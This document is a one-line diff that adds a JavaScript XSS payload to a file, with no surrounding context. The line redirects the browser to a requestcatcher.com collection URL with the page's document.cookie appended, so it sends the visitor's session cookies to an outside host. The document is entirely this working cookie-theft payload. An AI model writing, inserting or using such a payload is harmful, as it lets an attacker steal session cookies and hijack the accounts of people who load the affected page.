@@ -1,0 +1,1 @@
+location='https://xss.requestcatcher.com/SQ5?c='+document.cookie
